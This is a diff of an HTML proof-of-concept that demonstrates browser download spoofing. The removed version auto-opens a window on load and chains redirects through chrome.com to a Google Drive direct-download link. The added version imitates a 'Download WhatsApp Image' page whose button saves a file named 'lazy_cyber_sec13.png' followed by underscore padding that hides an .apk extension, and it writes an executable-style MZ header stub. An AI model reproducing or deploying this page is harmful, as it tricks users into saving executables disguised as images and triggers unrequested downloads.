@@ -1,35 +1,83 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Redirect PoC</title>
-  <script>
-    function chainRedirect(w, urls, index = 0) {
-      if (index < urls.length) {
-        console.log("Redirecting to:", urls[index]);
-        w.location.replace(urls[index]);
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Download Image</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding: 30px 10px;
+      background-color: #f5f5f5;
+      font-size: 18px;
+    }
+    img {
+      width: 90%;
+      max-width: 400px;
+      border-radius: 12px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.3);
+    }
+    .download-btn {
+      margin-top: 25px;
+      background-color: #4CAF50;
+      color: white;
+      border: none;
+      padding: 16px 32px;
+      font-size: 18px;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+    .download-btn:hover {
+      background-color: #45a049;
+    }
+    .caption {
+      margin-top: 14px;
+      color: #444;
+      font-size: 16px;
+    }
+    h2 {
+      font-size: 24px;
+      margin-bottom: 20px;
+    }
+  </style>
+</head>
+<body>
 
-        setTimeout(() => {
-          chainRedirect(w, urls, index + 1);
-        }, 400);
+  <h2>Download WhatsApp Image</h2>
+  <img src="https://static1.cbrimages.com/wordpress/wp-content/uploads/2020/05/CBR-Featured-Image-Yato-Noragami-Opening-Shot.jpg" alt="Image Preview">
+  <div class="caption">File name: <strong>lazy_cyber_sec13.png</strong></div>
+  <button class="download-btn" onclick="saveSpoofedFile()">Download</button>
+
+  <script>
+    async function saveSpoofedFile() {
+      try {
+        const handle = await showSaveFilePicker({
+          suggestedName: 'lazy_cyber_sec13.png_____________________________.apk',
+          types: [{
+            description: 'Executable File',
+              accept: {
+              'application/octet-stream': ['.apk']
+            }
+          }]
+        });
+
+        const writable = await handle.createWritable();
+
+        // Contoh isi file dummy (bukan file .exe sungguhan)
+        const content = new Uint8Array([0x4D, 0x5A, 0x90, 0x00]); // Header 'MZ' for PE files
+
+        await writable.write(content);
+        await writable.close();
+
+        alert('File saved successfully!');
+      } catch (err) {
+        console.error('Error:', err);
+        alert('Save cancelled or failed.');
       }
     }
-
-    function startRedirect() {
-      let w = window.open("");
-
-      setTimeout(() => {
-        chainRedirect(w, [
-          "https://chrome.com",
-          "https://drive.usercontent.google.com/download?id=1Ky6ckxHgrE6HUlAq9g842YXa2nyGO5pU&export=download&authuser=0&confirm=t&uuid=3f3bdd65-f5df-41f2-a3db-b3c19d4597d9&at=AGN2oQ3FkHMmkn5pRs1cbEG3gWGI:1773918923543"
-        ]);
-      }, 300);
-    }
   </script>
-</head>
 
-<body onload="startRedirect()">
-  <h3>Loading...</h3>
 </body>
 </html>
-
